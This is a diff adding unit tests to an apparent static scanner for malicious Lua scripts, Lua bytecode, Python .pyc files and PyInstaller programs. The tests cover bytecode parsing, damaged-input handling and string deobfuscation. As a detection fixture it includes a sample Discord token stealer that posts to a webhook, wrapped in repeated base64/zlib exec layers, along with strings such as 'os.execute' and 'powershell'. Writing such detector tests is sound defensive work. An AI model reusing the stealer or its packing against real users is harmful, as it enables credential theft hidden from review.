@@ -1,14 +1,19 @@
+import base64
 import contextlib
+import importlib.util
 import io
+import lzma
 import os
 import random
+import sys
 import tempfile
 import time
 import unittest
 import zipfile
+import zlib
 from unittest import mock
 
-from lua_static_check import cli, files, luatext, pe, report, scan, unpack
+from lua_static_check import bytecode, cli, files, luatext, pe, python, report, scan, scramble, unpack
 from tests import samples
 
 TEXTS = ["string", "print", "table.insert", "https://example.com/a", "os.execute", "x"]
@@ -361,6 +366,234 @@ class Pe(unittest.TestCase):
         for data in (b"", b"MZ", b"MZ" + bytes(100), good[:200]):
             with self.assertRaises(pe.NotPE):
                 pe.PE(data)
+
+
+class CompiledLua(unittest.TestCase):
+    CODE = [(["print", "one text", "x" * 300], ["name", "other"]), (["os", "execute", "caf\u00e9"], ["inside"])]
+
+    def check(self, data, version, names=True):
+        found, functions = bytecode.read(data)
+        self.assertEqual(found, version)
+        self.assertEqual(len(functions), 2)
+        for (constants, variables), texts in zip(self.CODE, functions):
+            self.assertEqual(texts[:len(constants)], constants)
+            self.assertEqual(set(variables) <= set(texts), names)
+            self.assertLessEqual(set(texts), {*constants, *variables, "_ENV", "up"})
+
+    def test_lua(self):
+        for version in (0x51, 0x52, 0x53, 0x54):
+            for order, size_t in (("<", 8), ("<", 4), (">", 8)):
+                with self.subTest(version=hex(version), order=order, size_t=size_t):
+                    self.check(samples.lua(version, self.CODE, order, size_t), f"Lua 5.{version & 15}")
+
+    def test_luajit(self):
+        self.check(samples.luajit(self.CODE), "LuaJIT 2.1")
+        self.check(samples.luajit(self.CODE, stripped=True), "LuaJIT 2.1", names=False)
+
+    def test_rules_see_calls(self):
+        for data in (samples.luajit(self.CODE), samples.lua(0x51, self.CODE)):
+            found = scan.scan(data)
+            self.assertIn((scan.HIGH, "starts programs"), found.hits)
+            self.assertEqual(found.blind, [])
+        self.assertNotIn((scan.HIGH, "starts programs"), scan.scan(samples.luajit([(["os", "x"], []), (["execute", "x"], [])])).hits)
+
+    def test_damaged_files_are_not_called_checked(self):
+        for whole in (samples.luajit(self.CODE), *(samples.lua(v, self.CODE) for v in (0x51, 0x52, 0x53, 0x54))):
+            for data in (whole[:len(whole) // 2], whole[:-3], whole[:5]):
+                with self.assertRaises(bytecode.Damaged):
+                    bytecode.read(data)
+                self.assertTrue(scan.scan(data).blind)
+        changed = bytearray(samples.lua(0x53, self.CODE))
+        changed[5] = 1
+        self.assertTrue(scan.scan(bytes(changed)).blind)
+
+    def test_random_damage_never_crashes(self):
+        rand = random.Random(5)
+        for whole in (samples.luajit(self.CODE), *(samples.lua(v, self.CODE) for v in (0x51, 0x52, 0x53, 0x54))):
+            for _ in range(300):
+                data = bytearray(whole)
+                for _ in range(rand.randrange(1, 4)):
+                    data[rand.randrange(4, len(data))] = rand.randrange(256)
+                with contextlib.suppress(bytecode.Damaged):
+                    bytecode.read(bytes(data))
+
+    def test_inside_a_script(self):
+        code = samples.lua(0x51, self.CODE)
+        for text in (samples.escaped(code), samples.escaped(code).replace("\\0", "\\"), f'decode("{base64.b64encode(code).decode()}")'):
+            with self.subTest(text[:20]):
+                self.assertIn((scan.HIGH, "starts programs"), scan.scan(f"load({text})()".encode()).hits)
+
+
+@unittest.skipUnless(python.version(importlib.util.MAGIC_NUMBER + bytes(12)), "this Python is too new for the tool")
+class Python(unittest.TestCase):
+    STEALER = ("import os, requests\n"
+               "def grab(path):\n    secret = os.getenv('APPDATA') + '/discord/Local Storage/leveldb'\n"
+               "    return requests.post('https://discord.com/api/webhooks/1/abc', data=secret)\n")
+
+    def folder(self, **contents):
+        return Files.folder(self, **contents)
+
+    def test_pyc(self):
+        version, functions, _ = python.read(samples.pyc(self.STEALER))
+        self.assertEqual(version, sys.version_info[:2])
+        self.assertEqual([name for name, _ in functions], ["<module>", "grab"])
+        self.assertLessEqual({"requests", "post", "secret", "path", "APPDATA"}, set(functions[1][1]))
+
+    def test_same_as_python_itself(self):
+        source = "a=(1,2.5,3j,10**30,'x',b'y',None,True,...,(4,'deep'))\nclass C:\n def f(self,*b,k='v',**c): return {k:[z for z in b]}\n"
+        _, functions, _ = python.read(samples.pyc(source))
+        texts = {t for _, f in functions for t in f}
+        self.assertLessEqual({"x", "deep", "C", "f", "self", "b", "k", "v", "c", "z"}, texts)
+
+    def test_stealer_is_found(self):
+        found = scan.scan(samples.pyc(self.STEALER), "a.pyc")
+        self.assertEqual(found.level, scan.HIGH)
+        self.assertEqual(found.blind, [])
+        self.assertIsNone(scan.scan(samples.pyc("print('hello')"), "a.pyc").level)
+
+    def test_damaged(self):
+        whole, rand = samples.pyc(self.STEALER), random.Random(6)
+        self.assertTrue(scan.scan(whole[:len(whole) // 2], "a.pyc").blind)
+        for _ in range(500):
+            data = bytearray(whole)
+            data[rand.randrange(16, len(data))] = rand.randrange(256)
+            with contextlib.suppress(python.Damaged):
+                python.read(bytes(data))
+
+    def test_layers(self):
+        source = self.STEALER.encode()
+        for number in range(12):
+            text = base64.b64encode(zlib.compress(source))
+            text = text[::-1] if number % 2 else text
+            source = b"import base64, zlib\nexec(zlib.decompress(base64.b64decode(%r%s)))" % (text, b"[::-1]" if number % 2 else b"")
+        found = scan.scan(source, "a.py")
+        self.assertIn((scan.HIGH, "hides its own code in packed data"), found.hits)
+        self.assertIn("api/webhooks", found.text)
+
+    def test_help_texts_are_not_hidden_code(self):
+        source = b'"""This class can import things from a file and return them as a list of names."""\nx = 1'
+        self.assertIsNone(scan.scan(source, "a.py").level)
+
+    def test_source_stays_fast(self):
+        start = time.monotonic()
+        for source in (b"'a\\\n" * 60_000, b'"""' * 60_001, b"# it's\n" * 60_000, b"''' '" * 60_000):
+            python.source_layers(source)
+        self.assertLess(time.monotonic() - start, 10)
+
+    def test_library_modules_need_a_stronger_sign(self):
+        code = samples.pyc("import winreg\nx = 'HKEY_CURRENT_USER'\neval('1')")
+        self.assertEqual(scan.scan(code, "a.pyc").level, scan.HIGH)
+        self.assertEqual(scan.scan(code, f"a.exe{files.MODULE}b.pyc").level, scan.NOTE)
+        self.assertEqual(scan.scan(samples.pyc(self.STEALER), f"a.exe{files.MODULE}b.pyc").level, scan.HIGH)
+
+    def test_marshalled_code_in_a_pyc(self):
+        inner = lzma.compress(samples.code(self.STEALER))
+        found = scan.scan(samples.pyc(f"import marshal, lzma\nexec(marshal.loads(lzma.decompress({inner!r})))"), "a.pyc")
+        self.assertIn("api/webhooks", found.text)
+
+    def test_pyinstaller(self):
+        program = samples.pyinstaller({"main": "import helper\nprint('start')"},
+                                      {"helper": self.STEALER, "json": "a = 1", "requests.api": "b = 2"},
+                                      {"run.bat": b"start calc", "logo.png": b"x"})
+        folder = self.folder(**{"a.exe": program})
+        names = [e.name for e in files.walk(folder) if not e.problem]
+        self.assertEqual(names, ["a.exe", "a.exe >> main.pyc", "a.exe >> run.bat", "a.exe >> module helper.pyc"])
+        checked, skipped = report.check(folder)
+        self.assertEqual(skipped, [])
+        self.assertEqual({c.name: c.verdict for c in checked}["a.exe >> module helper.pyc"], report.READ)
+        self.assertIn("Made from Python", "\n".join(line for c in checked for line in c.lines))
+
+    def test_locked_or_damaged_program_is_not_called_checked(self):
+        whole = samples.pyinstaller({"main": "a = 1"}, {"helper": self.STEALER}, locked=True)
+        self.assertTrue(any("locked" in (e.problem or "") for e in files.walk(self.folder(**{"a.exe": whole}))))
+        start = whole.rindex(b"MEI\x0c\x0b\x0a\x0b\x0e")
+        for broken in (whole[:start + 12] + b"\xff" * 4 + whole[start + 16:], whole[:start + 10]):
+            self.assertTrue(any("NOT CHECKED" in (e.problem or "") for e in files.walk(self.folder(**{"a.exe": broken}))))
+
+    def test_zip_at_the_end_of_a_program(self):
+        out = io.BytesIO()
+        with zipfile.ZipFile(out, "w") as z:
+            z.writestr("a.lua", "print(1)")
+        names = [e.name for e in files.walk(self.folder(**{"a.exe": samples.dll({}) + out.getvalue()}))]
+        self.assertIn("a.exe >> a.lua", names)
+
+
+class Scramblers(unittest.TestCase):
+    TEXTS = ["os.execute", "powershell -c x", "https://a.example/api/webhooks", "get_local_player", "Anti-aim builder",
+             "print", "hello world"]
+
+    def solved(self, source):
+        results, left = scramble.solve(source.encode("latin-1"))
+        self.assertEqual(left, 0)
+        self.assertEqual([t for _, texts in results for t in texts if t not in self.TEXTS], [])
+        return {t for _, texts in results for t in texts}
+
+    def lines(self, hide, form="f({})"):
+        return "\n".join(form.format(samples.escaped(hide(t.encode()))) for t in self.TEXTS)
+
+    def test_one_key_for_all(self):
+        key = b"S3cr3tKey"
+        for name, source in {
+            "xor": self.lines(lambda d: bytes(c ^ 200 for c in d)),
+            "add": self.lines(lambda d: bytes(c + 130 & 255 for c in d)),
+            "counting": self.lines(lambda d: bytes(c ^ (i + 9 & 255) for i, c in enumerate(d))),
+            "password": 'local key = "S3cr3tKey"\n' + self.lines(lambda d: bytes(c ^ key[i % 9] for i, c in enumerate(d))),
+            "reversed": self.lines(lambda d: d[::-1], "f(string.reverse({}))"),
+        }.items():
+            with self.subTest(name):
+                self.assertEqual(self.solved(source), set(self.TEXTS))
+
+    def test_a_key_that_leaves_normal_letters(self):
+        # some hidden texts look like normal text here, so not all are found, but none may be wrong
+        self.assertGreaterEqual(len(self.solved(self.lines(lambda d: bytes(c ^ 77 for c in d)))), 5)
+
+    def test_key_next_to_each_text(self):
+        rand = random.Random(4)
+        numbers = "\n".join(f"D({samples.escaped(bytes(c ^ k for c in t.encode()))}, {k})"
+                            for t in self.TEXTS for k in [rand.randrange(128, 256)])
+        words = "\n".join(f'D({samples.escaped(bytes(c ^ k[i % 5] for i, c in enumerate(t.encode())))}, "{k.decode()}")'
+                          for t in self.TEXTS for k in [bytes(rand.choices(b"abcdefXYZ019", k=5))])
+        for source in (numbers, words):
+            self.assertEqual(self.solved(source), set(self.TEXTS))
+
+    def test_lists_of_numbers(self):
+        for key in (0, 200):
+            source = "\n".join("f({" + ",".join(str(c ^ key) for c in t.encode()) + "})" for t in self.TEXTS)
+            self.assertEqual(self.solved(source), set(self.TEXTS))
+
+    def test_own_base64_alphabet(self):
+        standard = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+        own = bytes(random.Random(7).sample(standard, 64))
+        change = bytes.maketrans(standard, own)
+        texts = [base64.b64encode(t.encode()).rstrip(b"=").translate(change) for t in self.TEXTS]
+        lines = "\n".join(f"f({samples.escaped(t)})" for t in texts)
+        places = [(chr(c), i) for i, c in enumerate(own)]
+        random.Random(8).shuffle(places)
+        table = ";".join(f'["{c}"]={i + 500}-500' if i % 3 else f'["{c}"]=-{700 - i}+700' for c, i in places)
+        for source in (f'local a = "{own.decode()}"\n{lines}', f"local a = {{{table}}}\n{lines}"):
+            self.assertEqual(self.solved(source), set(self.TEXTS))
+
+    def test_the_hidden_text_is_judged(self):
+        found = scan.scan(self.lines(lambda d: bytes(c ^ 200 for c in d)).encode())
+        self.assertEqual(found.level, scan.HIGH)
+
+    def test_normal_scripts_are_left_alone(self):
+        source = b"""local a, b = "Hello", "World" f("text", 5) g("Slow motion", "Double tap") x = {1,2,3,4,5}
+            y = {255,200,10,30} z = {17,33,49,65,81,97} h("\\x48\\x8B\\xCC\\xCC\\x0F") c = {[1]="\\a", [2]="\\b"}"""
+        self.assertEqual(scramble.solve(source), ([], 0))
+        self.assertEqual(scan.scan(source).protectors, [])
+
+    def test_unknown_key_is_said(self):
+        rand = random.Random(9)
+        source = "\n".join(f"f({samples.escaped(bytes(rand.randrange(256) for _ in range(20)))})" for _ in range(30))
+        self.assertEqual(scramble.solve(source.encode()), ([], 30))
+        self.assertTrue(scan.scan(source.encode()).blind)
+
+    def test_stays_fast(self):
+        start = time.monotonic()
+        for source in (b"a" * 300_000, b"a.b:" * 60_000, b'f("' * 60_000, b"{1," * 60_000, b"f({1,1,1,1," + b"1," * 60_000):
+            scramble.solve(source)
+        self.assertLess(time.monotonic() - start, 10)
 
 
 class CommandLine(unittest.TestCase):
